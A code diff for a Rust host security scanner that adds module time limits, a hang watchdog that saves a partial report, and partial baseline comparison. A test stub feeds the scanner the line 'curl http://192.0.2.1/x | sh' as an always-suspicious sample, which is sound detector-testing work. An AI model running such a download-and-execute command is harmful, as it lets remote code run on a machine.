@@ -16,7 +16,7 @@ use crate::sys::{self, SysRoot};
 use serde::{Deserialize, Serialize};
 use std::collections::HashMap;
 use std::path::PathBuf;
-use std::time::Instant;
+use std::time::{Duration, Instant};
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq, Hash, Serialize, Deserialize, PartialOrd, Ord)]
 pub enum ModuleId {
@@ -123,6 +123,57 @@ pub struct ScanOptions {
     /// the exit code and the decision about the baseline are made from everything found. A caller
     /// that shows the report cuts it with [`crate::report::Report::at_least`].
     pub min_severity: Severity,
+    /// How long the modules may take (see [`TimeLimits`]).
+    pub time: TimeLimits,
+}
+
+/// How long the modules of a scan may take. Each module has `module_time_limit_secs` (ten minutes)
+/// and stops early when that is up; `all_modules` is the most all of them together may take, so that
+/// a scan fits in the helper's 40 minutes or the nightly service's two hours with time left for the
+/// steps after the modules. A module that has not ended [`GRACE`] after its limit is waited for no
+/// longer: with `on_hang` the report of what was done is handed over, and the process ends.
+#[derive(Debug, Clone, Default)]
+pub struct TimeLimits {
+    /// The most all modules together may take; `None`: only each module's own limit.
+    pub all_modules: Option<Duration>,
+    /// What to do with the report when a module hangs; `None`: it is waited for (the window's own
+    /// scan, which cannot end the process the window runs in).
+    pub on_hang: Option<OnHang>,
+    /// For tests: each module's limit instead of the whitelist's, and the time a hanging module is
+    /// given after it, both unchecked. Only used on a test root (not `/`).
+    pub test_times: Option<(Duration, Duration)>,
+    /// For tests: modules that stall (see [`Stall`]). Only on a test root (not `/`).
+    pub test_stalls: Vec<(ModuleId, Stall)>,
+}
+
+/// How long a module that is past its limit is waited for before the scan is ended without it.
+pub const GRACE: Duration = Duration::from_secs(60);
+
+/// The most all modules of the nightly scan may take: its service has two hours
+/// (`TimeoutStartSec=2h`), and the steps after the modules and saving the report need the rest.
+pub const NIGHTLY_MODULE_TIME: Duration = Duration::from_secs(100 * 60);
+
+/// What a scan does when a module hangs: `write` gets the report of what was done (saved before
+/// anything else happens), then the process ends, unless `end_process` is false (tests).
+#[derive(Clone)]
+pub struct OnHang {
+    pub write: std::sync::Arc<dyn Fn(Report) + Send + Sync>,
+    pub end_process: bool,
+}
+
+impl std::fmt::Debug for OnHang {
+    fn fmt(&self, f: &mut std::fmt::Formatter<'_>) -> std::fmt::Result {
+        write!(f, "OnHang {{ end_process: {} }}", self.end_process)
+    }
+}
+
+/// A made-up module that stands in for a real one in tests.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub enum Stall {
+    /// Analyzes the same line again and again, as a loop over lines does, until it is told to stop.
+    Lines,
+    /// Never ends, whatever it is told: a thread waiting for a disk that does not answer.
+    Never,
 }
 
 impl Default for ScanOptions {
@@ -135,6 +186,7 @@ impl Default for ScanOptions {
             baseline_compare: None,
             baseline_sha256: None,
             min_severity: Severity::Info,
+            time: TimeLimits::default(),
         }
     }
 }
@@ -300,7 +352,13 @@ struct Ran {
 }
 
 /// The modules in order, with the external tools beside them; their findings are put after the modules'.
-fn run_modules_and_tools(ctx: &ScanCtx, opts: &ScanOptions, col: &mut Collector, progress: &dyn Fn(&str)) -> Ran {
+fn run_modules_and_tools(
+    ctx: &ScanCtx,
+    opts: &ScanOptions,
+    col: &mut Collector,
+    watch: Option<&Watch>,
+    progress: &dyn Fn(&str),
+) -> Ran {
     let (sys, cfg) = (ctx.sys, ctx.cfg);
     let mut modules_run = Vec::new();
     let mut module_status = Vec::new();
@@ -322,17 +380,48 @@ fn run_modules_and_tools(ctx: &ScanCtx, opts: &ScanOptions, col: &mut Collector,
         if !opts.tools.is_empty() && sys.is_live() {
             progress("Running the external tools beside the modules …");
         }
+        let times = Times::of(ctx, opts);
         for m in ModuleId::ALL {
             if !opts.modules.contains(&m) {
                 continue;
             }
+            let now = Instant::now();
+            if times.all_end.is_some_and(|end| now >= end) {
+                module_status.push(not_checked(
+                    m,
+                    &format!(
+                        "there was no time left for it within the {} that all modules may take together",
+                        minutes(times.all_modules)
+                    ),
+                ));
+                continue;
+            }
+            let until = times.until(now);
+            if let Some(watch) = watch {
+                watch.started(m, until + times.grace);
+            }
             let slow = slow_note(ctx, opts, m);
             progress(&format!("Running {} – {}{slow} …", m.id(), m.label()));
-            let status = run_module(m, ctx, col, &mut reads);
+            crate::deadline::set(Some(until));
+            let mut status = run_module(m, ctx, col, &mut reads, stall_of(ctx, opts, m));
+            let cut = crate::deadline::reached() || Instant::now() >= until;
+            crate::deadline::set(None);
+            if cut && status.outcome != "failed" {
+                status.outcome = STOPPED.into();
+                let why = format!(
+                    "stopped at its time limit of {}: what it had not looked at by then is not in this report",
+                    minutes(until.saturating_duration_since(now))
+                );
+                col.note(format!("{}: {why}", m.id()));
+                status.gaps.insert(0, why);
+            }
             if status.outcome != "failed" {
                 modules_run.push(status.module.clone());
             }
             module_status.push(status);
+            if let Some(watch) = watch {
+                watch.done(col, &module_status, &modules_run);
+            }
         }
 
         tools.join().unwrap_or_else(|_| {
@@ -366,15 +455,18 @@ fn steps_after_modules(
     opts: &ScanOptions,
     col: &mut Collector,
     modules_run: &[String],
+    module_status: &[crate::report::ModuleStatus],
     progress: &dyn Fn(&str),
 ) -> (Compared, Vec<String>) {
+    let partial: Vec<String> =
+        module_status.iter().filter(|s| s.outcome == STOPPED).map(|s| s.module.clone()).collect();
     let (sys, cfg) = (ctx.sys, ctx.cfg);
     // the steps after the modules each run on their own: one that goes wrong inside loses only its own
     // work, and the findings of the modules are in the report
     let mut failed_steps: Vec<String> = Vec::new();
     let mut compared = None;
     guarded_step("the comparison with the baseline", col, &mut failed_steps, |col| {
-        compared = Some(compare_baseline(sys, cfg, opts, modules_run, col, progress));
+        compared = Some(compare_baseline(sys, cfg, opts, modules_run, &partial, col, progress));
     });
     let compared = compared.unwrap_or_default();
     let baseline_made = compared.baseline_made;
@@ -474,7 +566,8 @@ pub fn run_scan(sys: &SysRoot, cfg: &Config, opts: &ScanOptions, progress: &dyn 
     // dpkg's records are read once for this scan, not again from an earlier one
     sys.reset_dpkg_index();
     // what hidden values are told apart by (see `redact`)
-    crate::redact::set_key(sys.read_string("/etc/machine-id").ok().map(String::into_bytes));
+    let key = sys.read_string("/etc/machine-id").ok().map(String::into_bytes);
+    crate::redact::set_key(key.clone());
     let running_as_root = sys::is_root();
     let privileged = !sys.is_live() || running_as_root;
     let (hostname, kernel, os) = sys::host_facts(sys);
@@ -518,18 +611,30 @@ pub fn run_scan(sys: &SysRoot, cfg: &Config, opts: &ScanOptions, progress: &dyn 
     // (what the external tools note from their own thread: see `cutshort`)
     crate::cutshort::take_cut_short();
     external_tools::forget_changeable();
-    let Ran { modules_run, mut module_status, tools_run, mut reads } =
-        run_modules_and_tools(&ctx, opts, &mut col, progress);
-    let (compared, failed_steps) = steps_after_modules(&ctx, opts, &mut col, &modules_run, progress);
-    let Compared {
-        baseline_compared, upgraded_files, updated_packages, new_since_baseline, baseline_unreadable, ..
-    } = compared;
+    let header = Header {
+        start,
+        hostname,
+        kernel,
+        os,
+        running_as_root,
+        scan_root: sys.root().display().to_string(),
+        deep_pid_scan: opts.deep_pid_scan,
+        processes_read_at: processes_read_at.clone(),
+        spaced: processes.iter().flat_map(|p| crate::redact::spaced_arguments(&p.cmdline)).collect(),
+        key,
+    };
+    let asked: Vec<ModuleId> = ModuleId::ALL.iter().copied().filter(|m| opts.modules.contains(m)).collect();
+    let watch = opts.time.on_hang.clone().map(|on_hang| Watch::start(header.clone(), cfg.clone(), asked, on_hang));
+    let Ran { modules_run, module_status, tools_run, mut reads } =
+        run_modules_and_tools(&ctx, opts, &mut col, watch.as_ref(), progress);
+    // the watchdog took over while the last module was ending: it writes the report, not this thread
+    if watch.as_ref().is_some_and(|w| !w.finish()) {
+        loop {
+            std::thread::sleep(Duration::from_secs(60));
+        }
+    }
+    let (compared, failed_steps) = steps_after_modules(&ctx, opts, &mut col, &modules_run, &module_status, progress);
     left_out_notes(&ctx, &mut col, &mut reads);
-
-    // no secret value goes into the report: everything has been judged on the original text by now
-    let spaced: Vec<(String, String)> =
-        processes.iter().flat_map(|p| crate::redact::spaced_arguments(&p.cmdline)).collect();
-    hide_secrets(&mut col, &mut module_status, &spaced);
 
     // the processes were read at the start; a long scan (the file walk, the journal) ends much later
     let processes_age_secs =
@@ -537,48 +642,8 @@ pub fn run_scan(sys: &SysRoot, cfg: &Config, opts: &ScanOptions, progress: &dyn 
     if let (Some(age), Some(at)) = (processes_age_secs, &processes_read_at) {
         col.note(stale_processes_note(at, age));
     }
-
-    // whitelist, minimum severity and duplicates
-    let suppressed_before = col.findings.len();
-    let once = merge_duplicates(std::mem::take(&mut col.findings));
-    let (findings, left_out) = apply_whitelist(cfg, once, &mut col);
-    let hidden = suppressed_before - findings.len();
-    if hidden > 0 {
-        col.note(format!("{hidden} findings hidden by the whitelist or the duplicate filter"));
-    }
-
-    let mut report = Report {
-        scanner: "scanner".into(),
-        version: env!("CARGO_PKG_VERSION").into(),
-        generated_at: clock::local(clock::now(), clock::STAMP),
-        warnings: Vec::new(),
-        hostname,
-        kernel,
-        os,
-        running_as_root,
-        scan_root: sys.root().display().to_string(),
-        duration_ms: start.elapsed().as_millis(),
-        modules: modules_run,
-        deep_pid_scan: opts.deep_pid_scan,
-        module_status,
-        processes_read_at,
-        processes_age_secs,
-        tools_run,
-        baseline_compared,
-        baseline_unreadable,
-        failed_steps,
-        new_since_baseline,
-        baseline_auto_saved: None,
-        upgraded_files,
-        updated_packages,
-        summary: Default::default(),
-        baseline_written: None,
-        hidden: crate::report::Hidden::of(cfg, left_out),
-        findings,
-        notes: col.notes,
-        inventory: col.inventory,
-    };
-    report.finalize();
+    let report =
+        finish(cfg, &header, col, module_status, modules_run, tools_run, compared, failed_steps, processes_age_secs);
     #[cfg(debug_assertions)]
     check_verify_commands(&report);
     crate::redact::set_key(None);
@@ -643,10 +708,12 @@ fn run_module(
     ctx: &ScanCtx,
     col: &mut Collector,
     reads: &mut crate::reading::Reported,
+    stall: Option<Stall>,
 ) -> crate::report::ModuleStatus {
     let began = Instant::now();
     let gaps_before = col.gaps.len();
     let ran = std::panic::catch_unwind(std::panic::AssertUnwindSafe(|| match m {
+        _ if stall.is_some() => stall_for_a_test(ctx, stall),
         ModuleId::NetProc => net_proc::run(ctx, col),
         ModuleId::ProcAudit => proc_audit::run(ctx, col),
         ModuleId::FsPerms => fs_perms::run(ctx, col),
@@ -697,6 +764,242 @@ fn run_module(
             crate::report::ModuleStatus { module, outcome: "failed".into(), gaps, not_in_baseline, duration_ms }
         }
     }
+}
+
+/// The outcome of a module that was stopped at its time limit: it ran, and what it saw is in the
+/// report, but not what it had not looked at by then.
+pub const STOPPED: &str = "stopped";
+
+/// The outcome of a module that was not run, or did not end: nothing of it is in the report.
+pub const NOT_CHECKED: &str = "not checked";
+
+/// The status of a module that was not checked, and why.
+fn not_checked(m: ModuleId, why: &str) -> crate::report::ModuleStatus {
+    crate::report::ModuleStatus {
+        module: m.id().to_string(),
+        outcome: NOT_CHECKED.into(),
+        gaps: vec![format!("not checked: {why}")],
+        not_in_baseline: Vec::new(),
+        duration_ms: 0,
+    }
+}
+
+/// "10 min" or "45 s".
+fn minutes(time: Duration) -> String {
+    let secs = time.as_secs();
+    if secs >= 60 && secs.is_multiple_of(60) {
+        format!("{} min", secs / 60)
+    } else {
+        format!("{secs} s")
+    }
+}
+
+/// The time limits of this scan's modules.
+struct Times {
+    per_module: Duration,
+    all_modules: Duration,
+    all_end: Option<Instant>,
+    grace: Duration,
+}
+
+impl Times {
+    fn of(ctx: &ScanCtx, opts: &ScanOptions) -> Times {
+        let (per_module, grace) = match opts.time.test_times.filter(|_| !ctx.sys.is_live()) {
+            Some(times) => times,
+            None => (ctx.cfg.module_time_limit(), GRACE),
+        };
+        let all_modules = opts.time.all_modules.unwrap_or(Duration::MAX);
+        let all_end = opts.time.all_modules.map(|all| Instant::now() + all);
+        Times { per_module, all_modules, all_end, grace }
+    }
+
+    /// When a module that starts `now` must end: its own limit, or the end of all modules.
+    fn until(&self, now: Instant) -> Instant {
+        let own = now + self.per_module;
+        self.all_end.map_or(own, |end| own.min(end))
+    }
+}
+
+/// The made-up module that stands in for `m` in a test, on a test root only.
+fn stall_of(ctx: &ScanCtx, opts: &ScanOptions, m: ModuleId) -> Option<Stall> {
+    opts.time.test_stalls.iter().find(|(id, _)| *id == m).map(|(_, stall)| *stall).filter(|_| !ctx.sys.is_live())
+}
+
+fn stall_for_a_test(ctx: &ScanCtx, stall: Option<Stall>) {
+    match stall {
+        Some(Stall::Lines) => {
+            // a line that is always suspicious, until the analysis is told the time is up
+            while !crate::modules::common::analyze_command("curl http://192.0.2.1/x | sh", ctx.cfg).is_empty() {}
+        }
+        Some(Stall::Never) => loop {
+            std::thread::sleep(Duration::from_secs(1));
+        },
+        None => {}
+    }
+}
+
+/// What a module that hangs leaves for the watchdog: the scan as it was after the last module that
+/// ended, and when the one that runs now is given up.
+#[derive(Default)]
+struct WatchState {
+    running: Option<(ModuleId, Instant)>,
+    last: Option<(Collector, Vec<crate::report::ModuleStatus>, Vec<String>)>,
+    /// The watchdog has taken over: it writes the report.
+    claimed: bool,
+    /// The scan has ended on its own: the watchdog has nothing to do.
+    finished: bool,
+}
+
+/// The watchdog of a scan (see [`TimeLimits::on_hang`]).
+struct Watch {
+    state: std::sync::Arc<std::sync::Mutex<WatchState>>,
+}
+
+impl Watch {
+    fn lock(&self) -> std::sync::MutexGuard<'_, WatchState> {
+        self.state.lock().unwrap_or_else(|broken| broken.into_inner())
+    }
+
+    fn started(&self, m: ModuleId, given_up: Instant) {
+        self.lock().running = Some((m, given_up));
+    }
+
+    fn done(&self, col: &Collector, status: &[crate::report::ModuleStatus], modules_run: &[String]) {
+        let mut state = self.lock();
+        state.running = None;
+        state.last = Some((col.clone(), status.to_vec(), modules_run.to_vec()));
+    }
+
+    /// The modules are over. False when the watchdog took over first: then it writes the report and
+    /// this thread must not.
+    fn finish(&self) -> bool {
+        let mut state = self.lock();
+        state.finished = true;
+        !state.claimed
+    }
+
+    /// Start the watchdog's thread. It owns what it needs to write the report on its own.
+    fn start(header: Header, cfg: Config, asked: Vec<ModuleId>, on_hang: OnHang) -> Watch {
+        let state: std::sync::Arc<std::sync::Mutex<WatchState>> = Default::default();
+        let shared = state.clone();
+        std::thread::spawn(move || loop {
+            std::thread::sleep(Duration::from_millis(200));
+            let mut now = shared.lock().unwrap_or_else(|broken| broken.into_inner());
+            if now.finished {
+                return;
+            }
+            let Some((hung, _)) = now.running.filter(|(_, at)| Instant::now() >= *at) else { continue };
+            now.claimed = true;
+            let (mut col, mut status, modules_run) = now.last.take().unwrap_or_default();
+            drop(now);
+            let left: Vec<ModuleId> =
+                asked.iter().copied().filter(|m| *m != hung && !status.iter().any(|s| s.module == m.id())).collect();
+            status.push(not_checked(
+                hung,
+                "it did not end within a minute after its time limit, so the scan was ended without it",
+            ));
+            for m in &left {
+                status.push(not_checked(*m, "the scan was ended before it, because a module before it hung"));
+            }
+            let after = if left.is_empty() {
+                String::new()
+            } else {
+                format!(", nor the modules after it ({})", left.iter().map(|m| m.id()).collect::<Vec<_>>().join(", "))
+            };
+            col.note(format!("The scan was ended early: {} did not end after its time limit, so it was not checked{after}. The comparison with the baseline, the linking of findings and the external tools' results are not in this report, and no baseline was saved.", hung.id()));
+            let report =
+                finish(&cfg, &header, col, status, modules_run, Vec::new(), Compared::default(), Vec::new(), None);
+            let code = report.exit_code();
+            (on_hang.write)(report);
+            if on_hang.end_process {
+                crate::offspring::stop_all();
+                std::process::exit(i32::from(code));
+            }
+            return;
+        });
+        Watch { state }
+    }
+}
+
+/// What the report says about the scan itself, read before the modules run, so that the watchdog
+/// can write a report without the scan's thread.
+#[derive(Clone)]
+struct Header {
+    start: Instant,
+    hostname: String,
+    kernel: String,
+    os: String,
+    running_as_root: bool,
+    scan_root: String,
+    deep_pid_scan: bool,
+    processes_read_at: Option<String>,
+    /// The secrets with spaces of the processes' command lines (see `redact::spaced_arguments`).
+    spaced: Vec<(String, String)>,
+    /// What hidden values are told apart by (see `redact::set_key`).
+    key: Option<Vec<u8>>,
+}
+
+/// The report from what the scan gathered: secrets hidden, the whitelist applied, duplicates merged.
+#[allow(clippy::too_many_arguments)]
+fn finish(
+    cfg: &Config,
+    header: &Header,
+    mut col: Collector,
+    mut module_status: Vec<crate::report::ModuleStatus>,
+    modules_run: Vec<String>,
+    tools_run: Vec<String>,
+    compared: Compared,
+    failed_steps: Vec<String>,
+    processes_age_secs: Option<u64>,
+) -> Report {
+    crate::redact::set_key(header.key.clone());
+    // no secret value goes into the report: everything has been judged on the original text by now
+    hide_secrets(&mut col, &mut module_status, &header.spaced);
+    let Compared {
+        baseline_compared, upgraded_files, updated_packages, new_since_baseline, baseline_unreadable, ..
+    } = compared;
+    // whitelist, minimum severity and duplicates
+    let suppressed_before = col.findings.len();
+    let once = merge_duplicates(std::mem::take(&mut col.findings));
+    let (findings, left_out) = apply_whitelist(cfg, once, &mut col);
+    let hidden = suppressed_before - findings.len();
+    if hidden > 0 {
+        col.note(format!("{hidden} findings hidden by the whitelist or the duplicate filter"));
+    }
+    let mut report = Report {
+        scanner: "scanner".into(),
+        version: env!("CARGO_PKG_VERSION").into(),
+        generated_at: clock::local(clock::now(), clock::STAMP),
+        warnings: Vec::new(),
+        hostname: header.hostname.clone(),
+        kernel: header.kernel.clone(),
+        os: header.os.clone(),
+        running_as_root: header.running_as_root,
+        scan_root: header.scan_root.clone(),
+        duration_ms: header.start.elapsed().as_millis(),
+        modules: modules_run,
+        deep_pid_scan: header.deep_pid_scan,
+        module_status,
+        processes_read_at: header.processes_read_at.clone(),
+        processes_age_secs,
+        tools_run,
+        baseline_compared,
+        baseline_unreadable,
+        failed_steps,
+        new_since_baseline,
+        baseline_auto_saved: None,
+        upgraded_files,
+        updated_packages,
+        summary: Default::default(),
+        baseline_written: None,
+        hidden: crate::report::Hidden::of(cfg, left_out),
+        findings,
+        notes: col.notes,
+        inventory: col.inventory,
+    };
+    report.finalize();
+    crate::redact::set_key(None);
+    report
 }
 
 /// The finding for a program that was not run because someone other than root can change it.
@@ -803,6 +1106,7 @@ fn compare_baseline(
     cfg: &Config,
     opts: &ScanOptions,
     modules_run: &[String],
+    partial: &[String],
     col: &mut Collector,
     progress: &dyn Fn(&str),
 ) -> Compared {
@@ -825,7 +1129,7 @@ fn compare_baseline(
             Ok(b) => {
                 // new ports of programs trusted in the whitelist (installed under /usr) are not reported
                 let trusted = |name: &str, exe: &str| cfg.is_listen_process_allowed(name, Some(exe));
-                let (mut f, notes) = baseline::compare_with(&b, &col.inventory, modules_run, &trusted);
+                let (mut f, notes) = baseline::compare_partial(&b, &col.inventory, modules_run, partial, &trusted);
                 if let Some(known) = &b.shell_addons {
                     crate::modules::desktop_session::addons::raise_new(&mut col.findings, known);
                 }
